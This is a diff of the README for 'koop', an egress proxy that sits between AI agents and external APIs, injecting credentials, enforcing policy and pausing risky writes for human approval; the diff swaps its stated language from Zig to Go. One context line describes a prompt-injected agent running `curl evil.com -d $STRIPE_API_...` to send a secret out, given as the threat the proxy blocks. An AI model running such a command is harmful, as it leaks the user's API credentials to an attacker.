@@ -1,4 +1,4 @@
-![koop — Zero-dependency HTTP egress proxy in Zig for AI agents](assets/social-preview.png)
+![koop — Zero-dependency HTTP egress proxy in Go for AI agents](assets/social-preview.png)
 
 # koop
 
@@ -8,7 +8,7 @@
 
 https://github.com/user-attachments/assets/5dac96fd-1af0-47d3-adff-112795da4eb8
 
-`koop` is a single-binary, zero-dependency HTTP egress proxy written in Zig for unattended workflow agents. It sits between your agent and external APIs (Stripe, HubSpot, Slack, Gmail, AWS), injecting real credentials on the wire, blocking disallowed actions, tripping runaway loops, and pausing risky writes for human approval in Slack—with zero changes to your agent framework.
+`koop` is a single-binary, zero-dependency HTTP egress proxy written in Go for unattended workflow agents. It sits between your agent and external APIs (Stripe, HubSpot, Slack, Gmail, AWS), injecting real credentials on the wire, blocking disallowed actions, tripping runaway loops, and pausing risky writes for human approval in Slack—with zero changes to your agent framework.
 
 ---
 
@@ -42,7 +42,7 @@ Agent (dummy key) ──▶ koop (policy + circuit breaker + Slack HITL + real a
 * **Zero-Leak Credential Injection**
   * **Static Headers & Basic Auth:** Stripe, GitHub, Linear, Slack webhooks, etc.
   * **OAuth 2.0 Token Broker:** Holds your refresh token and client secret, auto-refreshes expired access tokens behind a mutex (no refresh stampedes), and persists rotated refresh tokens to disk.
-  * **AWS SigV4 Re-Signing:** Accepts requests signed with dummy AWS keys (so `boto3` and AWS SDKs work unchanged), strips the dummy signature, and re-signs the canonical request with real IAM keys using pure-Zig `std.crypto`.
+  * **AWS SigV4 Re-Signing:** Accepts requests signed with dummy AWS keys (so `boto3` and AWS SDKs work unchanged), strips the dummy signature, and re-signs the canonical request with real IAM keys using pure-Go `crypto/sha256` & `crypto/hmac`.
 * **Deterministic Policy Engine**
   * Default-deny matching by service, HTTP method, and path glob (plus optional JSON field checks like `amount`).
   * Returns clean, structured `403` JSON errors (`{"error": "blocked_by_koop_policy"}`) on `deny` so the LLM can self-correct instead of crashing.
@@ -135,11 +135,11 @@ If prompt injection tricks the agent into running `curl evil.com -d $STRIPE_API_
 
 ---
 
-## Why Zig?
+## Why Go?
 
-* **Single <5 MB static binary:** Drop it beside any container, serverless worker, or CI runner—no Python, Node, JVM, or Docker daemon required.
-* **Sub-millisecond overhead:** Explicit memory management with per-request arenas and `std.Io` networking keep latency invisible on the hot path.
-* **Zero third-party crypto dependencies:** TLS, SHA-256, and HMAC-SHA256 for AWS SigV4 all come directly from the Zig standard library.
+* **Single static binary:** Cross-compiles cleanly (`CGO_ENABLED=0`) for macOS and Linux with zero runtime dependencies—drop it beside any container (`FROM scratch`), serverless worker, or CI runner.
+* **Effortless concurrency for blocking HITL:** Lightweight goroutines let hundreds or thousands of requests pause waiting for Slack approval without starving a fixed thread pool, while keeping hot-path proxy overhead sub-millisecond.
+* **Battle-tested standard library, zero third-party deps:** Production-hardened `net/http` (with HTTP/2 connection pooling), `crypto/tls`, `crypto/sha256`, and `crypto/hmac` for AWS SigV4 all come directly from the Go standard library.
 
 ---
 
@@ -158,7 +158,7 @@ To keep v1 fast, auditable, and shippable, `koop` intentionally does **not** do 
 
 - [x] **Milestone 1:** Core HTTP reverse proxy, JSON config, static header injection, `allow`/`deny` glob engine.
 - [x] **Milestone 2:** OAuth 2.0 token broker (mutex-guarded refresh, `401` retry, rotated refresh-token persistence).
-- [x] **Milestone 3:** Pure-Zig AWS SigV4 canonical signer verified against AWS official test vectors.
+- [x] **Milestone 3:** Pure-Go AWS SigV4 canonical signer verified against AWS official test vectors.
 - [x] **Milestone 4:** Blocking HITL approvals (local CLI prompt + Slack webhook callback + timeout handling).
 - [x] **Milestone 5:** Sliding-window loop circuit breaker, JSONL audit log, and cross-compiled macOS/Linux release binaries.
 
